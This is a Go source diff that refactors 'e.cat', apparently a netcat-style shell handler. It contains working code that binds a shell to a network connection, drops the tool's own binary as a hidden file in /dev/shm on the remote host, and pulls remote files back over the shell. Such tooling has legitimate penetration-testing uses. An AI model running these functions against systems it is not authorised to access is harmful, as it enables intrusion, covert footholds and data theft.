@@ -1,4 +1,4 @@
-package main
+package pty
 
 import (
 	"encoding/base64"
@@ -12,9 +12,13 @@ import (
 	"strings"
 	"syscall"
 	"time"
+
+	"ecat/internal/args"
+	"ecat/internal/conn"
+	"ecat/internal/log"
 )
 
-func makeRaw() (restore func(), err error) {
+func MakeRaw() (restore func(), err error) {
 	noop := func() {}
 	cmd := exec.Command("stty", "-g")
 	cmd.Stdin = os.Stdin
@@ -35,10 +39,10 @@ func makeRaw() (restore func(), err error) {
 	}, nil
 }
 
-func attachConn(conn net.Conn, shellID int, execMode bool, outFile *os.File) {
-	restore, err := makeRaw()
+func AttachConn(c net.Conn, shellID int, execMode bool, outFile *os.File) {
+	restore, err := MakeRaw()
 	if err != nil {
-		io.Copy(os.Stdout, conn)
+		io.Copy(os.Stdout, c)
 		return
 	}
 	defer restore()
@@ -47,16 +51,16 @@ func attachConn(conn net.Conn, shellID int, execMode bool, outFile *os.File) {
 	syscall.SetNonblock(fd, true)
 	defer syscall.SetNonblock(fd, false)
 
-	var s *netShell
+	var s *conn.NetShell
 	if shellID > 0 {
-		s = findShell(shellID)
+		s = conn.FindShell(shellID)
 	}
 	shown := 0
 	emit := func() {
 		if s == nil {
 			return
 		}
-		str := s.buf.String()
+		str := s.Buf.String()
 		if len(str) <= shown {
 			return
 		}
@@ -66,7 +70,7 @@ func attachConn(conn net.Conn, shellID int, execMode bool, outFile *os.File) {
 		shown = len(str)
 	}
 	if s != nil {
-		fmt.Printf("\r\n%sattached sh%d; detach Ctrl+C%s\r\n", cDim, s.id, cReset)
+		fmt.Printf("\r\n%sattached sh%d; detach Ctrl+C%s\r\n", log.CDim, s.ID, log.CReset)
 	}
 	emit()
 
@@ -76,39 +80,38 @@ func attachConn(conn net.Conn, shellID int, execMode bool, outFile *os.File) {
 	for {
 		if n, _ := syscall.Read(fd, buf); n > 0 {
 			for i := 0; i < n; i++ {
-				if buf[i] == detachKey {
+				if buf[i] == conn.DetachKey {
 					detached = true
 					continue
 				}
-				if buf[i] == interactiveKey {
+				if buf[i] == InteractiveKey {
 					interactive = true
 					break
 				}
-				conn.Write(buf[i : i+1])
+				c.Write(buf[i : i+1])
 			}
 		}
 		if interactive {
 			interactive = false
-			interactivePrompt(s, conn, execMode)
-			restoreRaw()
-			conn.SetReadDeadline(time.Time{})
+			InteractivePrompt(s, c, execMode)
+			RestoreRaw()
+			c.SetReadDeadline(time.Time{})
 			syscall.SetNonblock(fd, true)
 		}
 		if execMode || s == nil {
-			conn.SetReadDeadline(time.Now().Add(20 * time.Millisecond))
-			n, rerr := conn.Read(buf)
+			c.SetReadDeadline(time.Now().Add(20 * time.Millisecond))
+			n, rerr := c.Read(buf)
 			if n > 0 {
-				writeNorm(buf[:n], outFile)
+				WriteNorm(buf[:n], outFile)
 			} else if rerr != nil {
 				if ne, ok := rerr.(net.Error); ok && ne.Timeout() {
-					// idle: loop back to poll stdin
 				} else {
 					break
 				}
 			}
 		} else {
 			emit()
-			if !s.running() {
+			if !s.Running() {
 				emit()
 				break
 			}
@@ -118,22 +121,20 @@ func attachConn(conn net.Conn, shellID int, execMode bool, outFile *os.File) {
 		}
 		time.Sleep(20 * time.Millisecond)
 	}
-	if s != nil && !s.running() {
-		info("shell sh%d closed.", s.id)
+	if s != nil && !s.Running() {
+		log.Info("shell sh%d closed.", s.ID)
 	} else if detached {
 		if s != nil {
-			info("detached; sh%d keeps running.", s.id)
+			log.Info("detached; sh%d keeps running.", s.ID)
 		} else {
-			info("detached.")
+			log.Info("detached.")
 		}
 	}
 }
 
-const interactiveKey = 0x1d
+const InteractiveKey = 0x1d
 
-// writeNorm writes p to stdout converting bare \n to \r\n so a raw terminal
-// does not staircase, and mirrors the raw bytes to outFile.
-func writeNorm(p []byte, outFile *os.File) {
+func WriteNorm(p []byte, outFile *os.File) {
 	out := make([]byte, 0, len(p)+8)
 	for i := 0; i < len(p); i++ {
 		c := p[i]
@@ -148,34 +149,32 @@ func writeNorm(p []byte, outFile *os.File) {
 	}
 }
 
-func restoreRaw() {
+func RestoreRaw() {
 	set := exec.Command("stty", "raw", "-echo", "-ixon")
 	set.Stdin = os.Stdin
 	set.Run()
 }
 
-func interactivePrompt(s *netShell, conn net.Conn, execMode bool) {
-	// stay in raw mode and do our own line editing so Ctrl+] (0x1d) is
-	// detected immediately instead of waiting for Enter in cooked mode.
+func InteractivePrompt(s *conn.NetShell, c net.Conn, execMode bool) {
 	syscall.SetNonblock(int(os.Stdin.Fd()), false)
 	signal.Ignore(os.Interrupt)
 	defer signal.Reset(os.Interrupt)
 
-	fmt.Printf("\r\n%s── e.cat interactive  (Ctrl+] resumes session) ──%s\r\n", cCyan, cReset)
-	fmt.Printf("%scommands: !<cmd> | inject | upload <local> [remote] | download <remote> [local] | help | exit%s\r\n", cDim, cReset)
+	fmt.Printf("\r\n%s── e.cat interactive  (Ctrl+] resumes session) ──%s\r\n", log.CCyan, log.CReset)
+	fmt.Printf("%scommands: !<cmd> | inject | upload <local> [remote] | download <remote> [local] | help | exit%s\r\n", log.CDim, log.CReset)
 	fd := int(os.Stdin.Fd())
 	for {
-		fmt.Printf("%se.cat>%s ", cCyan, cReset)
-		line, resume := readCmdLine(fd)
+		fmt.Printf("%se.cat>%s ", log.CCyan, log.CReset)
+		line, resume := ReadCmdLine(fd)
 		if resume {
 			fmt.Printf("\r\n")
 			return
 		}
 		if strings.HasPrefix(strings.TrimSpace(line), "!") {
-			runLocal(strings.TrimSpace(line)[1:])
+			RunLocal(strings.TrimSpace(line)[1:])
 			continue
 		}
-		parts := parseCmd(strings.TrimSpace(line))
+		parts := args.ParseCmd(strings.TrimSpace(line))
 		if len(parts) == 0 {
 			continue
 		}
@@ -184,27 +183,25 @@ func interactivePrompt(s *netShell, conn net.Conn, execMode bool) {
 			fmt.Println()
 			return
 		case "help":
-			fmt.Printf("%scommands:%s\n", cBold, cReset)
+			fmt.Printf("%scommands:%s\n", log.CBold, log.CReset)
 			fmt.Printf("  !<cmd>                       run a system command on YOUR machine\n")
 			fmt.Printf("  inject                       load e.cat into remote RAM (/dev/shm)\n")
 			fmt.Printf("  upload <local> [remote]      send local file -> remote (default /tmp/<name>)\n")
 			fmt.Printf("  download <remote> [local]    fetch remote file -> local (default ./<name>)\n")
 			fmt.Printf("  exit                         back to shell (Ctrl+] also resumes)\n")
 		case "inject":
-			interactiveInject(s, conn, execMode)
+			InteractiveInject(s, c, execMode)
 		case "upload":
-			interactiveUpload(s, conn, execMode, parts[1:])
+			InteractiveUpload(s, c, execMode, parts[1:])
 		case "download":
-			interactiveDownload(s, conn, execMode, parts[1:])
+			InteractiveDownload(s, c, execMode, parts[1:])
 		default:
-			warn("unknown command: %s (try: help)", parts[0])
+			log.Warn("unknown command: %s (try: help)", parts[0])
 		}
 	}
 }
 
-// runLocal executes a command on the local machine with a cooked terminal so
-// interactive programs behave, then restores raw mode for the prompt.
-func runLocal(cmd string) {
+func RunLocal(cmd string) {
 	cmd = strings.TrimSpace(cmd)
 	if cmd == "" {
 		return
@@ -217,13 +214,10 @@ func runLocal(cmd string) {
 	c.Stdout = os.Stdout
 	c.Stderr = os.Stdout
 	c.Run()
-	restoreRaw()
+	RestoreRaw()
 }
 
-// readCmdLine reads one line from fd in raw mode with manual echo. It returns
-// resume=true when Ctrl+] (0x1d) is pressed, so the caller can jump back to
-// the session without pressing Enter.
-func readCmdLine(fd int) (string, bool) {
+func ReadCmdLine(fd int) (string, bool) {
 	var out []byte
 	b := make([]byte, 1)
 	for {
@@ -236,17 +230,17 @@ func readCmdLine(fd int) (string, bool) {
 		}
 		c := b[0]
 		switch {
-		case c == 0x1d: // Ctrl+] -> resume
+		case c == 0x1d:
 			return string(out), true
 		case c == '\r' || c == '\n':
 			fmt.Print("\r\n")
 			return string(out), false
-		case c == 0x7f || c == 0x08: // backspace
+		case c == 0x7f || c == 0x08:
 			if len(out) > 0 {
 				out = out[:len(out)-1]
 				fmt.Print("\b \b")
 			}
-		case c == 0x03: // Ctrl+C ignored at prompt
+		case c == 0x03:
 		case c >= 0x20:
 			out = append(out, c)
 			fmt.Printf("%c", c)
@@ -254,57 +248,54 @@ func readCmdLine(fd int) (string, bool) {
 	}
 }
 
-func remoteWrite(s *netShell, conn net.Conn, b string) error {
+func RemoteWrite(s *conn.NetShell, c net.Conn, b string) error {
 	if s != nil {
-		s.mu.Lock()
-		_, err := s.conn.Write([]byte(b))
-		s.mu.Unlock()
+		s.Mu.Lock()
+		_, err := s.Conn.Write([]byte(b))
+		s.Mu.Unlock()
 		return err
 	}
-	_, err := conn.Write([]byte(b))
+	_, err := c.Write([]byte(b))
 	return err
 }
 
-func normalize(b []byte) string {
+func Normalize(b []byte) string {
 	return strings.ReplaceAll(strings.ReplaceAll(string(b), "\r\n", "\n"), "\r", "\n")
 }
 
-func randToken() string {
+func RandToken() string {
 	return fmt.Sprintf("%x", time.Now().UnixNano())
 }
 
-// waitMarker waits until token appears in the remote output and returns all
-// accumulated normalized output seen so far. onProgress, if non-nil, is called
-// with the number of accumulated bytes as they arrive.
-func waitMarker(s *netShell, conn net.Conn, token string, timeout time.Duration, onProgress func(int)) (string, bool) {
+func WaitMarker(s *conn.NetShell, c net.Conn, token string, timeout time.Duration, onProgress func(int)) (string, bool) {
 	deadline := time.Now().Add(timeout)
 	needle := "\n" + token + "\n"
 	if s == nil {
 		acc := make([]byte, 0, 4096)
 		buf := make([]byte, 32*1024)
 		for time.Now().Before(deadline) {
-			conn.SetReadDeadline(time.Now().Add(200 * time.Millisecond))
-			n, err := conn.Read(buf)
+			c.SetReadDeadline(time.Now().Add(200 * time.Millisecond))
+			n, err := c.Read(buf)
 			if n > 0 {
 				acc = append(acc, buf[:n]...)
 				if onProgress != nil {
 					onProgress(len(acc))
 				}
-				if strings.Contains(normalize(acc), needle) {
-					return normalize(acc), true
+				if strings.Contains(Normalize(acc), needle) {
+					return Normalize(acc), true
 				}
 			}
 			if err != nil {
 				if ne, ok := err.(net.Error); ok && ne.Timeout() {
 					continue
 				}
-				return normalize(acc), strings.Contains(normalize(acc), needle)
+				return Normalize(acc), strings.Contains(Normalize(acc), needle)
 			}
 		}
-		return normalize(acc), strings.Contains(normalize(acc), needle)
+		return Normalize(acc), strings.Contains(Normalize(acc), needle)
 	}
 	for time.Now().Before(deadline) {
-		txt := normalize([]byte(s.buf.String()))
+		txt := Normalize([]byte(s.Buf.String()))
 		if onProgress != nil {
 			onProgress(len(txt))
 		}
@@ -313,11 +304,11 @@ func waitMarker(s *netShell, conn net.Conn, token string, timeout time.Duration,
 		}
 		time.Sleep(50 * time.Millisecond)
 	}
-	txt := normalize([]byte(s.buf.String()))
+	txt := Normalize([]byte(s.Buf.String()))
 	return txt, strings.Contains(txt, needle)
 }
 
-func human(n int64) string {
+func Human(n int64) string {
 	const unit = 1024
 	if n < unit {
 		return fmt.Sprintf("%dB", n)
@@ -330,7 +321,7 @@ func human(n int64) string {
 	return fmt.Sprintf("%.1f%cB", float64(n)/float64(div), "KMGTPE"[exp])
 }
 
-func printProgress(off, total int64, label string) {
+func PrintProgress(off, total int64, label string) {
 	if total <= 0 {
 		return
 	}
@@ -341,58 +332,57 @@ func printProgress(off, total int64, label string) {
 	if pct > 100 {
 		pct = 100
 	}
-	fmt.Printf("\r%s: %d%% (%s/%s)", label, pct, human(off), human(total))
+	fmt.Printf("\r%s: %d%% (%s/%s)", label, pct, Human(off), Human(total))
 }
 
-func interactiveInject(s *netShell, conn net.Conn, execMode bool) {
+func InteractiveInject(s *conn.NetShell, c net.Conn, execMode bool) {
 	exe, err := os.Executable()
 	if err != nil {
-		errp("inject: %v", err)
+		log.Errp("inject: %v", err)
 		return
 	}
 	data, err := os.ReadFile(exe)
 	if err != nil {
-		errp("inject: %v", err)
+		log.Errp("inject: %v", err)
 		return
 	}
 
 	b64 := base64.StdEncoding.EncodeToString(data)
 	const line = 120
 	remote := "/dev/shm/.e.cat"
-	token := randToken()
+	token := RandToken()
 	done := "DONE_" + token
 	total := int64(len(b64))
 	var sent int64
 
 	go func() {
-		remoteWrite(s, conn, "rm -f "+remote+"\n")
-		// Use heredoc for portable base64 decode
-		remoteWrite(s, conn, "cat > '"+remote+".b64' << 'ECAT_EOF'\n")
+		RemoteWrite(s, c, "rm -f "+remote+"\n")
+		RemoteWrite(s, c, "cat > '"+remote+".b64' << 'ECAT_EOF'\n")
 		for i := 0; i < len(b64); i += line {
 			end := i + line
 			if end > len(b64) {
 				end = len(b64)
 			}
-			remoteWrite(s, conn, b64[i:end]+"\n")
+			RemoteWrite(s, c, b64[i:end]+"\n")
 			sent = int64(end)
-			printProgress(sent, total, "inject")
+			PrintProgress(sent, total, "inject")
 		}
-		remoteWrite(s, conn, "ECAT_EOF\n")
-		remoteWrite(s, conn, "base64 -d < '"+remote+".b64' > '"+remote+"' && rm -f '"+remote+".b64' && chmod +x '"+remote+"'\n")
-		remoteWrite(s, conn, "echo "+done+"\n")
+		RemoteWrite(s, c, "ECAT_EOF\n")
+		RemoteWrite(s, c, "base64 -d < '"+remote+".b64' > '"+remote+"' && rm -f '"+remote+".b64' && chmod +x '"+remote+"'\n")
+		RemoteWrite(s, c, "echo "+done+"\n")
 	}()
-	if _, ok := waitMarker(s, conn, done, 300*time.Second, nil); ok {
+	if _, ok := WaitMarker(s, c, done, 300*time.Second, nil); ok {
 		fmt.Println()
-		info("inject: e.cat loaded into RAM at %s", remote)
+		log.Info("inject: e.cat loaded into RAM at %s", remote)
 	} else {
 		fmt.Println()
-		warn("inject: timed out waiting for remote")
+		log.Warn("inject: timed out waiting for remote")
 	}
 }
 
-func interactiveUpload(s *netShell, conn net.Conn, execMode bool, args []string) {
+func InteractiveUpload(s *conn.NetShell, c net.Conn, execMode bool, args []string) {
 	if len(args) < 1 {
-		warn("usage: upload <local> [remote]")
+		log.Warn("usage: upload <local> [remote]")
 		return
 	}
 	local := args[0]
@@ -402,48 +392,48 @@ func interactiveUpload(s *netShell, conn net.Conn, execMode bool, args []string)
 	}
 	data, err := os.ReadFile(local)
 	if err != nil {
-		errp("upload: %v", err)
+		log.Errp("upload: %v", err)
 		return
 	}
 	b64 := base64.StdEncoding.EncodeToString(data)
-	token := randToken()
+	token := RandToken()
 	done := "DONE_" + token
 
 	go func() {
-		// Use heredoc for portable base64 decode (works in bash, fish, zsh, sh)
-		remoteWrite(s, conn, "cat > '"+remote+".b64' << 'ECAT_EOF'\n")
+		RemoteWrite(s, c, "cat > '"+remote+".b64' << 'ECAT_EOF'\n")
 		const line = 120
 		total := int64(len(data))
 		var sent int64
 		if len(b64) == 0 {
-			printProgress(0, 0, "upload")
+			PrintProgress(0, 0, "upload")
 		}
 		for i := 0; i < len(b64); i += line {
 			end := i + line
 			if end > len(b64) {
 				end = len(b64)
 			}
-			remoteWrite(s, conn, b64[i:end]+"\n")
+			RemoteWrite(s, c, b64[i:end]+"\n")
 			sent = int64(end) * 3 / 4
 			if sent > total {
 				sent = total
 			}
-			printProgress(sent, total, "upload")
+			PrintProgress(sent, total, "upload")
 		}
-		remoteWrite(s, conn, "ECAT_EOF\n")
-		remoteWrite(s, conn, "base64 -d < '"+remote+".b64' > '"+remote+"' && rm -f '"+remote+".b64'\n")
-		remoteWrite(s, conn, "echo "+done+"\n")
+		fmt.Println()
+		RemoteWrite(s, c, "ECAT_EOF\n")
+		RemoteWrite(s, c, "base64 -d < '"+remote+".b64' > '"+remote+"' && rm -f '"+remote+".b64'\n")
+		RemoteWrite(s, c, "echo "+done+"\n")
 	}()
-	if _, ok := waitMarker(s, conn, done, 120*time.Second, nil); ok {
-		info("upload: %s -> %s (%d bytes)", local, remote, len(data))
+	if _, ok := WaitMarker(s, c, done, 120*time.Second, nil); ok {
+		log.Info("upload: %s -> %s (%d bytes)", local, remote, len(data))
 	} else {
-		warn("upload: timed out waiting for remote")
+		log.Warn("upload: timed out waiting for remote")
 	}
 }
 
-func interactiveDownload(s *netShell, conn net.Conn, execMode bool, args []string) {
+func InteractiveDownload(s *conn.NetShell, c net.Conn, execMode bool, args []string) {
 	if len(args) < 1 {
-		warn("usage: download <remote> [local]")
+		log.Warn("usage: download <remote> [local]")
 		return
 	}
 	remote := args[0]
@@ -451,54 +441,72 @@ func interactiveDownload(s *netShell, conn net.Conn, execMode bool, args []strin
 	if len(args) >= 2 {
 		local = args[1]
 	}
-	token := randToken()
+	token := RandToken()
 	start := "START_" + token
 	end := "END_" + token
 
-	// Portable: base64 outputs to stdout, capture between markers
-	if err := remoteWrite(s, conn, "echo "+start+" && base64 '"+remote+"' && echo "+end+"\n"); err != nil {
-		errp("download: %v", err)
+	if err := RemoteWrite(s, c, "echo "+start+" && base64 '"+remote+"' && echo "+end+"\n"); err != nil {
+		log.Errp("download: %v", err)
 		return
 	}
 	prog := func(n int) {
-		fmt.Printf("\rdownload: %s received", human(int64(n)*3/4))
+		fmt.Printf("\rdownload: %s received", Human(int64(n)*3/4))
 	}
-	txt, ok := waitMarker(s, conn, end, 120*time.Second, prog)
+	txt, ok := WaitMarker(s, c, end, 120*time.Second, prog)
 	fmt.Println()
 	if !ok {
-		warn("download: timed out waiting for remote")
+		log.Warn("download: timed out waiting for remote")
 		return
 	}
 	si := strings.Index(txt, "\n"+start+"\n")
 	ei := strings.Index(txt, "\n"+end)
 	if si < 0 || ei < 0 || ei <= si {
-		warn("download: markers not found")
+		log.Warn("download: markers not found")
 		return
 	}
 	payload := txt[si+len(start)+2 : ei]
 	payload = strings.Join(strings.Fields(payload), "")
 	raw, err := base64.StdEncoding.DecodeString(payload)
 	if err != nil {
-		errp("download: decode: %v", err)
+		log.Errp("download: decode: %v", err)
 		return
 	}
 	if err := os.WriteFile(local, raw, 0644); err != nil {
-		errp("download: %v", err)
+		log.Errp("download: %v", err)
 		return
 	}
-	info("download: %s -> %s (%d bytes)", remote, local, len(raw))
+	log.Info("download: %s -> %s (%d bytes)", remote, local, len(raw))
 }
 
-func cmdShellAttach(id int) {
-	s := findShell(id)
+func CmdShellAttach(id int) {
+	s := conn.FindShell(id)
 	if s == nil {
-		warn("no such shell: sh%d", id)
+		log.Warn("no such shell: sh%d", id)
 		return
 	}
-	if !s.running() {
-		fmt.Print(s.buf.String())
-		info("shell sh%d already closed.", id)
+	if !s.Running() {
+		fmt.Print(s.Buf.String())
+		log.Info("shell sh%d already closed.", id)
 		return
 	}
-	attachConn(s.conn, id, s.execMode, nil)
+	AttachConn(s.Conn, id, s.ExecMode, nil)
+}
+
+func RunExecPlain(conn net.Conn, eCmd, cCmd string) {
+	var cmd *exec.Cmd
+	if cCmd != "" {
+		cmd = exec.Command("/bin/sh", "-c", cCmd)
+	} else {
+		parts := args.ParseCmd(eCmd)
+		if len(parts) == 0 {
+			return
+		}
+		cmd = exec.Command(parts[0], parts[1:]...)
+	}
+	cmd.Stdin = conn
+	cmd.Stdout = conn
+	cmd.Stderr = conn
+	if err := cmd.Run(); err != nil {
+		conn.Close()
+	}
 }
